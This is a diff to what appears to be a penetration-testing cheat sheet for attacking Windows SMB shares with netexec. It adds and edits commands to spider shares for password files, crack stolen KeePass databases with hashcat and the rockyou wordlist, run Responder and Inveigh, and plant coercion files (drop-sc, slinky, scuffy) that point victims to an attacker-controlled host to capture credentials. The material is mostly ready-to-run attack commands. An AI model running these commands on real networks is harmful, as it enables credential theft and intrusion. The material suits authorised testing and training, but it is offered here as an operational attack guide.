@@ -232,19 +232,19 @@ netexec smb <TARGET> -u <USER> -p '<PASSWORD>' --share <SHARE> --put-file <IN_FI
 
 #### `spider`
 
-**Search for filename PATTERN like `password`**
+**Search for *filename* PATTERN like `password`**
 ```bash
 netexec smb <TARGET> -u <USER> -p '<PASSWORD>' --spider <SHARE> --pattern "<PATTERN>"
 ```
 
-**Search for file contents PATTERN like `password`**
+**Search for file *contents* PATTERN like `password`**
 ```bash
 netexec smb <TARGET> -u <USER> -p '<PASSWORD>' --spider <SHARE> --content --regex "<PATTERN>"
 ```
 
 **Show all files in share**
 ```bash
-netexec smb <TARGET> -u <USER> -p '<PASSWORD>' --spider <SHARE> --regex .
+netexec smb <TARGET> -u <USER> -p '<PASSWORD>' --spider <SHARE> --only-files
 ```
 
 #### `spider_plus`
@@ -281,12 +281,21 @@ grep -A1 -i password /tmp/export.xml
 nxc smb <TARGET> -u <USER> -p '<PASSWORD>' -M keepass_trigger -o ACTION=CLEAN KEEPASS_CONFIG_PATH=<XML_CONFIG>
 ```
 
+#### Crack KeePass Database
+
+```bash
+keepass2john <DB_FILE>.kdbx > keepass_crackme.txt
+
+hashcat --user -m 13400 keepass_crackme.txt /usr/share/wordlists/rockyou.txt
+```
+
 #### Open KeePass
 
 ```bash
 sudo apt install -y flatpak
 flatpak remote-add --user --if-not-exists flathub https://dl.flathub.org/repo/flathub.flatpakrepo
 flatpak install --assumeyes --user flathub org.keepassxc.KeePassXC
+
 flatpak run org.keepassxc.KeePassXC
 ```
 
@@ -308,9 +317,7 @@ sudo responder -I <INTERFACE> -wv
 .\Inveigh.exe -LLMNR Y -NBNS Y -Console 5 -FileOutput Y
 
 # Drop the coercion file on the writable share
-nxc smb <DC_IP> -u <USER> -p '<PASSWORD>' -M drop-sc -o URL=\\<ATTACKER_IP>\secret FILENAME=secret
-nxc smb <DC_IP> -u <USER> -p '<PASSWORD>' -M slinky -o SERVER=<ATTACKER_IP> NAME=important
-nxc smb <DC_IP> -u <USER> -p '<PASSWORD>' -M scuffy -o SERVER=<ATTACKER_IP> NAME=update
+nxc smb <TARGET> -u <USER> -p '<PASSWORD>' -M drop-sc -o URL=\\<ATTACKER_IP>\secret FILENAME=secret -M slinky -o SERVER=<ATTACKER_IP> NAME=important -M scuffy -o SERVER=<ATTACKER_IP> NAME=update
 ```
 
 ## DC Vulnerability Scanning
